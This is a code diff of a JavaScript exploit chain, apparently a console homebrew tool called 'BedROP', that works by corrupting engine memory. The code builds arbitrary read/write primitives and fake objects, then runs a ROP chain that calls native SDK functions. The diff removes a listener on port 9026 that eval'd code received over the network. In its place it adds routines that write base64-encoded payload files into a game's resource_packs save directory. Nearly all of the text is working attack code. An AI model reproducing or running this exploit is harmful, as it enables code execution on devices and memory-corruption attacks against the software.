@@ -164,9 +164,9 @@
         let VICTIM_MARKERS, OOB2_MARKERS;
         let victim_arr, sentinel_obj, obj_arr, oob2;
         let double_template, template_biguint, template_obj_arr, string2;
-
+        let map1 = null;
         for (let attempt = 0; attempt < 8 && oob_arr_temp === null; attempt++) {
-            let map1 = new Map();
+            map1 = new Map();
             map1.set(1, 1);
             map1.set(hole, 1);
 
@@ -687,17 +687,27 @@
         if (BigInt(string2_value) !== 0x54584554n) {
             throw new Error("Could not create stable primitives. Try again.");
         }
-        await log("Got stable rw primitive");
-        // Heal the corrupted array: repoint its elements at a real donor
-        // FixedDoubleArray AND shrink its length to match. The original code
-        // only swapped elements, leaving length=512 over a 2-element store;
-        // the GC then reads 512 slots past the store and traces garbage.
-        // This build has 64-bit slots: elements at +0x10, length at +0x18.
+        // ---- Heal BEFORE any await (each await is a GC window) ------------
+        // cand's JSArray header: repoint elements at a real donor store and
+        // shrink length to match (64-bit slots: elements +0x10, length +0x18).
         let donor = [0.0, 0.0];
         const donor_addr = addrof(donor);
         write64(jsarr_addr + 16n, read64(donor_addr + 16n));
         write64(jsarr_addr + 24n, read64(donor_addr + 24n));
+        // CRITICAL: the abandoned original store at jsarr_addr+0x20 still has
+        // its OWN length field (jsarr_addr+0x28) set to Smi 512 by the setup
+        // block. Even though cand no longer points at it, the GC sweeper reads
+        // that header, computes size 0x1010, and swallows every following
+        // object (VICTIM_MARKERS, victim_arr, obj_arr, oob2, ...) into the dead
+        // store's range, freeing them while live references remain. Restore
+        // its real length (3 doubles -> Smi 6) so the iterator advances correctly.
+        write64(jsarr_addr + 0x28n, 6n);
+        // Neutralize the corrupted map table.
+        const clean_map   = new Map();
+        const clean_table = read64(addrof(clean_map) + 0x18n);
+        write64(addrof(map1) + 0x18n, clean_table);
 
+        await log("Got stable rw primitive");
 
         function get_backing_store(typed_array) {
             const obj_addr = addrof(typed_array);
@@ -814,7 +824,7 @@
         // x23 = caller's x23   
         // x24 = caller's x24   
         // x30 = 0x2450084
-        
+     
         const rop_chain_addr = get_backing_store(fake_rop) + 0x4008n; // align 0x10
         await log("rop_chain @ " + toHex(rop_chain_addr));
         
@@ -906,7 +916,7 @@
         
         // Overwrite chi to point to fake_chi
         const orig_chi_tagged = read64(fti_addr + 0x30n);
-        write64(fti_addr + 0x30n, fake_chi + 1n);
+        // write64(fti_addr + 0x30n, fake_chi + 1n);
         
         // Create fake_chi
         const chi_map      = read64(chi_addr + 0x00n);
@@ -926,6 +936,7 @@
             const x21_leak = fake_chi_full + 0x1n;
             const pivot_vtable = fake_chi_full + 0x600n;
             const restore_context = fake_chi_full + 0xB00n;
+            write64(fti_addr + 0x30n, fake_chi + 1n);
 
             function dispatch_callback(target, x0 = 0n, x2 = 0n) {
                 write64(x21_leak + 0xF20n, target);
@@ -1177,6 +1188,8 @@
             write64(rop_chain_addr + 0x308n, rop_epilogue);               // x30
 
             func.callable.apply(func, zeroArray);
+            write64(fti_addr + 0x30n, orig_chi_tagged);
+
             return read64(fake_rop_return_full);
         }
 
@@ -1219,270 +1232,124 @@
             free(errarg_buffer);
             return ret;
         }
-
-        // ==== remote JS loader ====
-        const PORT = 9026;
-
-        const MAXSIZE = 500 * 1024;
-
-        const F_Socket     = sdk_base + 0x159980n;  // nn::socket::Socket(int, int, int)
-        const F_Bind       = sdk_base + 0x159870n;  // nn::socket::Bind(int, const sockaddr*, uint)
-        const F_Listen     = sdk_base + 0x159900n;  // nn::socket::Listen(int, int)
-        const F_Accept     = sdk_base + 0x159850n;  // nn::socket::Accept(int, sockaddr*, uint*)
-        const F_Connect    = sdk_base + 0x159890n;  // nn::socket::Connect(int, const sockaddr*, uint)
-        const F_GetSockName = sdk_base + 0x1598d0n; // nn::socket::GetSockName(int, sockaddr*, uint*)
-        const F_SetSockOpt = sdk_base + 0x159920n;  // nn::socket::SetSockOpt(int, int, int, const void*, uint)
-        const F_Recv       = sdk_base + 0x1597d0n;  // nn::socket::Recv(int, void*, size_t, int)
-        const F_Send       = sdk_base + 0x159810n;  // nn::socket::Send(int, const void*, size_t, int)
-        const F_SockClose  = sdk_base + 0x1599d0n;  // nn::socket::Close(int)
-
-        const AF_INET = 2;
-        const SOCK_STREAM = 1;
-        const SOCK_DGRAM = 2;
-        const SOL_SOCKET = 0xffff;
-        const SO_REUSEADDR = 4;
-
-        function socket(domain, type, protocol) {
-            return BigInt.asIntN(32, call_rop(F_Socket, BigInt(domain), BigInt(type), BigInt(protocol)));
+        function fopen(filename, mode) {
+            const filename_addr = alloc_string(filename);
+            const mode_addr = alloc_string(mode);
+            const ret = call_rop(F_fopen, filename_addr, mode_addr);
+            free(filename_addr);
+            free(mode_addr);
+            return ret;
         }
 
-        function bind(fd, addr, addrlen) {
-            return BigInt.asIntN(32, call_rop(F_Bind, fd, addr, BigInt(addrlen)));
+        function fwrite(ptr, size, nmemb, stream) {
+            return call_rop(F_fwrite, ptr, BigInt(size), BigInt(nmemb), stream);
         }
 
-        function listen(fd, backlog) {
-            return BigInt.asIntN(32, call_rop(F_Listen, fd, BigInt(backlog)));
+        function fclose(stream) {
+            return call_rop(F_fclose, stream);
         }
 
-        function accept(fd, addr, addrlen) {
-            return BigInt.asIntN(32, call_rop(F_Accept, fd, addr, addrlen));
+        function commitSaveData(mount) {
+            const mount_addr = alloc_string(mount);
+            const ret = call_rop(F_commitSaveData, mount_addr);
+            free(mount_addr);
+            return ret;
         }
-
-        function connect(fd, addr, addrlen) {
-            return BigInt.asIntN(32, call_rop(F_Connect, fd, addr, BigInt(addrlen)));
+        function mkdir(path) {
+            const path_addr = alloc_string(path);
+            const ret = call_rop(F_mkdir, path_addr);
+            free(path_addr);
+            return ret;
         }
+        // // ==== remote JS loader ====
+        // const PORT = 9026;
 
-        function getsockname(fd, addr, addrlen) {
-            return BigInt.asIntN(32, call_rop(F_GetSockName, fd, addr, addrlen));
-        }
+        // const MAXSIZE = 500 * 1024;
 
-        function setsockopt(fd, level, optname, optval, optlen) {
-            return BigInt.asIntN(32, call_rop(F_SetSockOpt, fd, BigInt(level), BigInt(optname), optval, BigInt(optlen)));
-        }
+        // const F_Socket     = sdk_base + 0x159980n;  // nn::socket::Socket(int, int, int)
+        // const F_Bind       = sdk_base + 0x159870n;  // nn::socket::Bind(int, const sockaddr*, uint)
+        // const F_Listen     = sdk_base + 0x159900n;  // nn::socket::Listen(int, int)
+        // const F_Accept     = sdk_base + 0x159850n;  // nn::socket::Accept(int, sockaddr*, uint*)
+        // const F_Connect    = sdk_base + 0x159890n;  // nn::socket::Connect(int, const sockaddr*, uint)
+        // const F_GetSockName = sdk_base + 0x1598d0n; // nn::socket::GetSockName(int, sockaddr*, uint*)
+        // const F_SetSockOpt = sdk_base + 0x159920n;  // nn::socket::SetSockOpt(int, int, int, const void*, uint)
+        // const F_Recv       = sdk_base + 0x1597d0n;  // nn::socket::Recv(int, void*, size_t, int)
+        // const F_Send       = sdk_base + 0x159810n;  // nn::socket::Send(int, const void*, size_t, int)
+        // const F_SockClose  = sdk_base + 0x1599d0n;  // nn::socket::Close(int)
 
-        function recv(fd, buf, len, flags) {
-            return BigInt.asIntN(32, call_rop(F_Recv, fd, buf, BigInt(len), BigInt(flags)));
-        }
+        const F_fopen = sdk_base + 0x56de90n;
+        const F_fwrite = sdk_base + 0x646770n;
+        const F_fclose = sdk_base + 0x595b00n;
+        const F_commitSaveData = sdk_base + 0xab580n;
+        const F_mkdir = sdk_base + 0x094be0n;
+        // const AF_INET = 2;
+        // const SOCK_STREAM = 1;
+        // const SOCK_DGRAM = 2;
+        // const SOL_SOCKET = 0xffff;
+        // const SO_REUSEADDR = 4;
+        function base64ToUint8Array(base64) {
+            const chars = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+            const lookup = new Uint8Array(128);
+            for (let i = 0; i < chars.length; i++) lookup[chars.charCodeAt(i)] = i;
 
-        function send(fd, buf, len, flags) {
-            return BigInt.asIntN(32, call_rop(F_Send, fd, buf, BigInt(len), BigInt(flags)));
-        }
+            const clean = base64.replace(/[\s=]/g, "");
+            const byteLength = (clean.length * 3) >> 2;
+            const bytes = new Uint8Array(byteLength);
 
-        function close(fd) {
-            return BigInt.asIntN(32, call_rop(F_SockClose, fd));
-        }
+            let p = 0;
+            for (let i = 0; i < clean.length; i += 4) {
+                const c1 = lookup[clean.charCodeAt(i)];
+                const c2 = lookup[clean.charCodeAt(i + 1)];
+                const c3 = lookup[clean.charCodeAt(i + 2)];
+                const c4 = lookup[clean.charCodeAt(i + 3)];
 
-        const sockaddr_in = malloc(16);
-        const addrlen = malloc(8);
-        const enable = malloc(4);
-        const payload_buf = malloc(MAXSIZE);
-        const line_buf = malloc(2048);
-
-        let _log_socket_fd = null;
-        const _loader_old_log = window.log;
-        window.log = async function (message) {
-            if (_log_socket_fd !== null) {
-                try {
-                    const line = String(message) + "\n";
-                    write_string(line_buf, line);
-                    send(_log_socket_fd, line_buf, text_encode(line).length, 0);
-                } catch (e) {}
+                bytes[p++] = (c1 << 2) | (c2 >> 4);
+                if (i + 2 < clean.length) bytes[p++] = ((c2 & 15) << 4) | (c3 >> 2);
+                if (i + 3 < clean.length) bytes[p++] = ((c3 & 3) << 6) | c4;
             }
-            return _loader_old_log(message);
-        };
-
-        function create_socket() {
-            for (let i = 0; i < 16; i++) write8(sockaddr_in + BigInt(i), 0);
-
-            const sock_fd = socket(AF_INET, SOCK_STREAM, 0);
-            if (sock_fd === -1n) {
-                throw new Error("Socket creation failed: " + toHex(sock_fd));
-            }
-
-            write32(enable, 1);
-            setsockopt(sock_fd, SOL_SOCKET, SO_REUSEADDR, enable, 4);
-
-            write8(sockaddr_in, 16n);
-            write8(sockaddr_in + 1n, 2n);
-            write16(sockaddr_in + 2n, BigInt(((PORT & 0xff) << 8) | (PORT >> 8)));
-            write32(sockaddr_in + 4n, 0n);
-
-            const bind_ret = bind(sock_fd, sockaddr_in, 16);
-            if (bind_ret === -1n) {
-                close(sock_fd);
-                throw new Error("Bind failed: " + toHex(bind_ret));
-            }
-
-            const listen_ret = listen(sock_fd, 3);
-            if (listen_ret === -1n) {
-                close(sock_fd);
-                throw new Error("Listen failed: " + toHex(listen_ret));
-            }
-
-            return sock_fd;
+            return bytes;
         }
 
-        function get_current_ip() {
-            const fd = socket(AF_INET, SOCK_DGRAM, 0);
-            if (fd === -1n) return null;
-
-            write8(sockaddr_in, 16n);
-            write8(sockaddr_in + 1n, 2n);
-            write16(sockaddr_in + 2n, 0x5000n);
-            write32(sockaddr_in + 4n, 0x08080808n);
-            write32(sockaddr_in + 8n, 0n);
-            write32(sockaddr_in + 12n, 0n);
-
-            const connect_ret = connect(fd, sockaddr_in, 16);
-            if (connect_ret === -1n) {
-                close(fd);
-                return null;
-            }
-
-            write32(addrlen, 16);
-            const name_ret = getsockname(fd, sockaddr_in, addrlen);
-            close(fd);
-            if (name_ret === -1n) return null;
-
-            const a = Number(read8(sockaddr_in + 4n));
-            const b = Number(read8(sockaddr_in + 5n));
-            const c = Number(read8(sockaddr_in + 6n));
-            const d = Number(read8(sockaddr_in + 7n));
-            if (a === 0 && b === 0 && c === 0 && d === 0) return null;
-
-            return a + "." + b + "." + c + "." + d;
-        }
-
-        async function remote_js_loader() {
-            try { Network.resetNetworkCommunication(); } catch (e) {}
-
-            let setupFails = 0;
-
-            while (true) {
-                let current_ip = get_current_ip();
-                let announced = false;
-                while (current_ip === null) {
-                    if (!announced) {
-                        await log("network down - waiting for network..");
-                        announced = true;
-                    }
-                    await sleep(2000);
-                    current_ip = get_current_ip();
+        async function install_payload(contentsManifest) {
+            let fileNum = 0;
+            mkdir("user0:/games/com.mojang/resource_packs/payload");
+            mkdir("user0:/games/com.mojang/resource_packs/payload/hbui");
+            fclose(fopen("user0:/games/com.mojang/resource_packs/payload/content.zipe", "wb"));
+            for (const [file, base64contents] of Object.entries(contentsManifest)) {
+                await log('Installing file: ' + file + ' (' + (fileNum + 1) + '/' + Object.keys(contentsManifest).length + ')');
+                const writeFile = fopen("user0:/games/com.mojang/resource_packs/payload/" + file, "wb");
+                if (!writeFile) {
+                    throw new Error('Failed to open file: ' + file);
                 }
-                await log("current IP: " + current_ip);
+                const utf8_str = base64ToUint8Array(base64contents);
 
-                let sock_fd;
-                try {
-                    sock_fd = create_socket();
-                    setupFails = 0;
-                } catch (err) {
-                    setupFails++;
-                    if (setupFails % 3 === 0) {
-                        try { Network.resetNetworkCommunication(); } catch (e) {}
-                    }
-                    await log("listener setup failed: " + err.message);
-                    await sleep(2000);
-                    continue;
+                const buffer = malloc(utf8_str.length);
+                for (let i = 0; i < utf8_str.length; i++) { 
+                    write8(buffer + BigInt(i), BigInt(utf8_str[i]));
                 }
-
-                const network_str = current_ip + ":" + PORT;
-
-                let acceptFails = 0;
-                let badConns = 0;
-                while (true) {
-                    try {
-                        await log("Awaiting payload at " + network_str);
-
-                        write32(addrlen, 16);
-                        const client_fd = accept(sock_fd, sockaddr_in, addrlen);
-
-                        if (client_fd === -1n) {
-                            acceptFails++;
-                            if (acceptFails >= 2) break;
-                            continue;
-                        }
-                        acceptFails = 0;
-
-                        let total_read = 0;
-                        let read_error = false;
-
-                        while (total_read < MAXSIZE) {
-                            const bytes_read = recv(
-                                client_fd,
-                                payload_buf + BigInt(total_read),
-                                MAXSIZE - total_read,
-                                0
-                            );
-
-                            const n = Number(bytes_read);
-
-                            if (n === 0) break;
-                            if (n < 0) {
-                                await log("read() error: " + n);
-                                read_error = true;
-                                break;
-                            }
-
-                            total_read += n;
-                        }
-
-                        if (read_error || total_read === 0) {
-                            await log(read_error ? "connection dropped" : "No valid data received");
-                            close(client_fd);
-                            badConns++;
-                            if (badConns >= 3) break;
-                            continue;
-                        }
-                        badConns = 0;
-
-                        const bytes = new Array(total_read);
-                        for (let i = 0; i < total_read; i++) {
-                            bytes[i] = Number(read8(payload_buf + BigInt(i)));
-                        }
-
-                        const js_code = bytes_to_string(bytes);
-
-                        write32(enable, 1);
-                        setsockopt(client_fd, SOL_SOCKET, 0x800, enable, 4);
-                        _log_socket_fd = client_fd;
-
-                        await log("Executing payload...");
-                        try {
-                            try {
-                                await eval(js_code);
-                                await log("Executed successfully");
-                            } catch (e) {
-                                await log("Error in payload: " + e.message);
-                                await log(e.stack);
-                            }
-                        } finally {
-                            _log_socket_fd = null;
-                            close(client_fd);
-                        }
-
-                    } catch (e) {
-                        await log("ERROR in accept loop: " + e.message);
-                        await log(e.stack);
-                    }
-                }
-
-                close(sock_fd);
-                await log("listener dead - rebuilding on port " + PORT);
+                fwrite(buffer, 1, utf8_str.length, writeFile);
+                fclose(writeFile);
+                await log('File installed: ' + file);
+                free(buffer);
+                fileNum++;
+                fileFinished = true;
             }
+            commitSaveData("user0");
+            await log('All files installed successfully.');
+            await log('Installation complete.');
         }
-        await log("BedROP 1.0 by teseting. Thanks to Gezine");
-        remote_js_loader();        
-        
+    
+        await log("BedROP 1.1 by teseting. Thanks to Gezine");
+ 
+        await log("Installing Payload...");
+
+        while (window.encoded_payloads === undefined) {
+            await new Promise(resolve => setTimeout(resolve, 100));
+        }
+        await install_payload(window.encoded_payloads)
+        while (true) {
+            await new Promise(resolve => setTimeout(resolve, 100));
+        }
     } catch (e) {                
         await log('EXCEPTION: ' + e.message);
         await log(e.stack);
